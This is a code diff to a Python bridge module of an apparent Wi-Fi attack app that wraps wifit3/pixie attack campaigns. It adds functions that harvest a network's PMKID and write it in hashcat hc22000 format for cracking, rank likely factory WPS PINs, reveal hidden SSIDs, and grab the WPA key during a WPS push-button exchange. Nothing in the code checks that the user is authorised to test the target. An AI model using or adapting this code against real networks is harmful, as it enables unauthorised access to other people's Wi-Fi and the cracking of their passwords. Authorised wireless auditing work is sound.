@@ -9,6 +9,7 @@ No Python exception crosses into Kotlin: all calls return a dict with ok=True/Fa
 from __future__ import annotations
 
 import asyncio
+import inspect
 import logging
 import os
 import threading
@@ -105,6 +106,12 @@ _active_session_meta: Dict[str, Any] = {}
 
 
 def _safe_run(coro, timeout: Optional[float] = None):
+    # Every engine call is awaited on the worker loop; a non-awaitable here would
+    # otherwise surface as the opaque "a coroutine is required" from run_coro.
+    if not inspect.isawaitable(coro):
+        raise TypeError(
+            f"Internal async error: expected a coroutine, got {type(coro).__name__}"
+        )
     return _WORKER.run_coro(coro, timeout=timeout)
 
 
@@ -126,6 +133,10 @@ class _BridgeUI:
 
     def error(self, msg: str):
         self._record("ERROR", msg)
+
+    def param(self, msg: str):
+        """A protocol value dumped verbatim (E-Nonce, PKR, E-Hash...)."""
+        self._record("PARAM", msg)
 
     def clients(self, snapshot: dict):
         """Streams an airodump-style client snapshot (MAC + RSSI) to the UI.
@@ -388,6 +399,11 @@ def scan(timeout: float = 25.0, include_all: bool = True,
                     "vendor": getattr(ap, "vendor", "") or "",
                     "model": getattr(ap, "model", "") or "",
                     "clients": int(getattr(ap, "clients", 0) or 0),
+                    "wpa3": bool(getattr(ap, "wpa3", False)),
+                    "transition": bool(getattr(ap, "transition", False)),
+                    "pmf_capable": bool(getattr(ap, "pmf_capable", False)),
+                    "pmf_required": bool(getattr(ap, "pmf_required", False)),
+                    "pbc_active": bool(getattr(ap, "pbc_active", False)),
                 })
 
             if result_aps:
@@ -545,6 +561,7 @@ def capture_handshake(
                     "client_mac": "",
                     "pair": "",
                     "path": "",
+                    "hc22000_path": "",
                     "frames": 0,
                     "eapol_frames": 0,
                     "messages": [],
@@ -565,6 +582,7 @@ def capture_handshake(
                     "client_mac": "",
                     "pair": "",
                     "path": "",
+                    "hc22000_path": "",
                     "frames": 0,
                     "eapol_frames": 0,
                     "messages": [],
@@ -618,6 +636,7 @@ def capture_handshake(
                 "client_mac": getattr(result, "client_mac", "") or "",
                 "pair": getattr(result, "pair", "") or "",
                 "path": result.path or "",
+                "hc22000_path": getattr(result, "hc22000_path", "") or "",
                 "frames": int(result.frames or 0),
                 "eapol_frames": int(result.eapol_frames or 0),
                 "messages": [int(m) for m in (result.messages or [])],
@@ -641,6 +660,7 @@ def capture_handshake(
                 "client_mac": "",
                 "pair": "",
                 "path": "",
+                "hc22000_path": "",
                 "frames": 0,
                 "eapol_frames": 0,
                 "messages": [],
@@ -653,6 +673,259 @@ def capture_handshake(
                 "error": str(exc),
                 "traceback": tb,
             }
+
+
+def _write_pmkid_hc22000(folder: str, bssid: str, ssid: str,
+                        pmkid_hex: str, client_mac: str) -> str:
+    """Write the PMKID as a hashcat ``-m 22000`` (hc22000) ``WPA*01*`` line.
+
+    Format: ``WPA*01*PMKID*MAC_AP*MAC_STA*ESSID***`` (the three empty fields
+    are ANonce, EAPOL and MESSAGEPAIR; a plain PSK PMKID is HMAC-SHA1, so the
+    message-pair byte stays empty). The file is a ``.hc22000`` that hashcat
+    accepts directly; no legacy ``.16800`` file is produced.
+    """
+    from pathlib import Path
+
+    if not pmkid_hex:
+        return ""
+    base = Path(folder) if folder else Path("captures")
+    try:
+        base.mkdir(parents=True, exist_ok=True)
+    except Exception:
+        return ""
+    mac_ap = (bssid or "").replace(":", "").replace("-", "").lower()
+    mac_client = (client_mac or "").replace(":", "").replace("-", "").lower()
+    if len(mac_ap) != 12 or len(mac_client) != 12:
+        return ""
+    essid = (ssid or "").encode("utf-8", errors="replace").hex()
+    name = f"PMKID_{mac_ap.upper()}_{int(time.time())}.hc22000"
+    path = base / name
+    try:
+        path.write_text(
+            f"WPA*01*{pmkid_hex.lower()}*{mac_ap}*{mac_client}*{essid}***\n",
+            encoding="utf-8",
+        )
+    except Exception:
+        return ""
+    return str(path)
+
+
+def pmkid_attack(
+    bssid: str,
+    ssid: str,
+    channel: int,
+    timeout: float = 60.0,
+    folder: str = "",
+    on_log: Optional[Callable[[str], None]] = None,
+) -> Dict[str, Any]:
+    """Harvest the PMKID of one WPA2-PSK network.
+
+    The heavy lifting stays in wifit3's ``PmkidHarvestAttack`` campaign; this
+    wrapper resolves the target from the live array (which holds the parsed
+    RSN/AKM element the campaign needs), runs it on the worker loop and writes
+    the resulting hash to ``folder``.
+    """
+    global _active_session
+    empty = {
+        "ok": False,
+        "harvested": False,
+        "pmkid": "",
+        "client_mac": "",
+        "path": "",
+        "elapsed_s": 0.0,
+        "attempts": 0,
+        "notes": [],
+        "error": "",
+    }
+    with _OP_LOCK:
+        try:
+            if _active_session is None:
+                return {**empty, "error": "Adapter session not open"}
+            if not isinstance(channel, int) or isinstance(channel, bool) \
+                    or channel < 1 or channel > 14:
+                return {
+                    **empty,
+                    "error": f"Unknown or invalid channel ({channel}) for {bssid}",
+                }
+
+            from pixie.live import AccessPoint
+
+            target = AccessPoint(
+                bssid=(bssid or "").lower(),
+                ssid=ssid or "",
+                channel=int(channel),
+            )
+            ui = _BridgeUI(callback=on_log)
+            logger.info(
+                "PIXIE_SCAN: pmkid_attack target bssid=%s channel=%d",
+                bssid,
+                channel,
+            )
+            result = _safe_run(
+                _active_session.pmkid_harvest(target, timeout=float(timeout), ui=ui),
+                timeout=max(30.0, float(timeout) + 45.0),
+            )
+            result = dict(result or {})
+            for key, value in empty.items():
+                result.setdefault(key, value)
+            if result.get("harvested") and result.get("pmkid"):
+                result["path"] = _write_pmkid_hc22000(
+                    folder,
+                    bssid,
+                    ssid,
+                    result["pmkid"],
+                    result.get("client_mac", ""),
+                )
+            result["logs"] = ui.logs
+            return result
+        except BaseException as exc:
+            tb = traceback.format_exc()
+            logger.error("PIXIE_SCAN: pmkid_attack() failed: %s\n%s", exc, tb)
+            return {**empty, "error": str(exc), "traceback": tb}
+
+
+def known_pins(
+    bssid: str,
+    ssid: str = "",
+    vendor: str = "",
+    model: str = "",
+) -> Dict[str, Any]:
+    """Ranked factory/algorithmic WPS PIN candidates for one BSSID (offline)."""
+    try:
+        from wifit3.campaigns.wps.wps_algos import pins_for
+
+        pins = pins_for(bssid or "", ssid or "", vendor or "", model or "")
+        return {"ok": True, "pins": list(pins[:24]), "total": len(pins), "error": ""}
+    except BaseException as exc:
+        logger.error("PIXIE_SCAN: known_pins() failed: %s", exc)
+        return {"ok": False, "pins": [], "total": 0, "error": str(exc)}
+
+
+def wps_probe(
+    bssid: str,
+    ssid: str,
+    channel: int,
+    on_log: Optional[Callable[[str], None]] = None,
+) -> Dict[str, Any]:
+    """One active WPS M1 probe: does the AP answer a WPS association?"""
+    global _active_session
+    empty = {"ok": False, "detail": "", "vendor": "", "model": "", "logs": [], "error": ""}
+    with _OP_LOCK:
+        try:
+            if _active_session is None:
+                return {**empty, "error": "Adapter session not open"}
+            if not isinstance(channel, int) or isinstance(channel, bool) or channel < 1 or channel > 14:
+                return {**empty, "error": f"invalid channel ({channel})"}
+            from pixie.live import AccessPoint
+
+            target = AccessPoint(bssid=(bssid or "").lower(), ssid=ssid or "", channel=int(channel))
+            ui = _BridgeUI(callback=on_log)
+            result = _safe_run(_active_session.wps_probe(target, ui=ui), timeout=45.0)
+            result = {**empty, **dict(result or {})}
+            result["logs"] = ui.logs
+            return result
+        except BaseException as exc:
+            logger.error("PIXIE_SCAN: wps_probe() failed: %s", exc)
+            return {**empty, "error": str(exc)}
+
+
+def decloak(
+    bssid: str,
+    ssid: str,
+    channel: int,
+    timeout: float = 45.0,
+    on_log: Optional[Callable[[str], None]] = None,
+) -> Dict[str, Any]:
+    """Reveal a hidden AP's SSID with wifit3's DecloakCampaign."""
+    global _active_session
+    empty = {"ok": False, "ssid": "", "detail": "", "sent": 0, "planned": 0,
+             "logs": [], "error": ""}
+    with _OP_LOCK:
+        try:
+            if _active_session is None:
+                return {**empty, "error": "Adapter session not open"}
+            if not isinstance(channel, int) or isinstance(channel, bool) or channel < 1 or channel > 14:
+                return {**empty, "error": f"invalid channel ({channel})"}
+            from pixie.live import AccessPoint
+
+            target = AccessPoint(bssid=(bssid or "").lower(), ssid=ssid or "", channel=int(channel))
+            ui = _BridgeUI(callback=on_log)
+            result = _safe_run(
+                _active_session.decloak(target, timeout=float(timeout), ui=ui),
+                timeout=max(30.0, float(timeout) + 30.0),
+            )
+            result = {**empty, **dict(result or {})}
+            result["logs"] = ui.logs
+            return result
+        except BaseException as exc:
+            logger.error("PIXIE_SCAN: decloak() failed: %s", exc)
+            return {**empty, "error": str(exc)}
+
+
+def pbc_capture(
+    bssid: str,
+    ssid: str,
+    channel: int,
+    timeout: float = 60.0,
+    on_log: Optional[Callable[[str], None]] = None,
+) -> Dict[str, Any]:
+    """Opportunistic WPS Push-Button capture (PSK from M8)."""
+    global _active_session
+    empty = {"ok": False, "psk": "", "detail": "", "status": "", "logs": [], "error": ""}
+    with _OP_LOCK:
+        try:
+            if _active_session is None:
+                return {**empty, "error": "Adapter session not open"}
+            if not isinstance(channel, int) or isinstance(channel, bool) or channel < 1 or channel > 14:
+                return {**empty, "error": f"invalid channel ({channel})"}
+            from pixie.live import AccessPoint
+
+            target = AccessPoint(bssid=(bssid or "").lower(), ssid=ssid or "", channel=int(channel))
+            ui = _BridgeUI(callback=on_log)
+            result = _safe_run(
+                _active_session.pbc_capture(target, timeout=float(timeout), ui=ui),
+                timeout=max(30.0, float(timeout) + 30.0),
+            )
+            result = {**empty, **dict(result or {})}
+            result["logs"] = ui.logs
+            return result
+        except BaseException as exc:
+            logger.error("PIXIE_SCAN: pbc_capture() failed: %s", exc)
+            return {**empty, "error": str(exc)}
+
+
+def deauth_watch(
+    bssid: str,
+    ssid: str,
+    channel: int,
+    timeout: float = 20.0,
+    on_log: Optional[Callable[[str], None]] = None,
+) -> Dict[str, Any]:
+    """Passive deauth/disassoc counter for one AP's channel (read-only)."""
+    global _active_session
+    empty = {"ok": False, "total": 0, "reasons": [], "logs": [], "error": ""}
+    with _OP_LOCK:
+        try:
+            if _active_session is None:
+                return {**empty, "error": "Adapter session not open"}
+            if not isinstance(channel, int) or isinstance(channel, bool) \
+                    or channel < 1 or channel > 14:
+                return {**empty, "error": f"invalid channel ({channel})"}
+            from pixie.live import AccessPoint
+
+            target = AccessPoint(bssid=(bssid or "").lower(), ssid=ssid or "",
+                                 channel=int(channel))
+            ui = _BridgeUI(callback=on_log)
+            result = _safe_run(
+                _active_session.deauth_watch(target, timeout=float(timeout), ui=ui),
+                timeout=max(15.0, float(timeout) + 20.0),
+            )
+            result = {**empty, **dict(result or {})}
+            result["logs"] = ui.logs
+            return result
+        except BaseException as exc:
+            logger.error("PIXIE_SCAN: deauth_watch() failed: %s", exc)
+            return {**empty, "error": str(exc)}
 
 
 def crack(
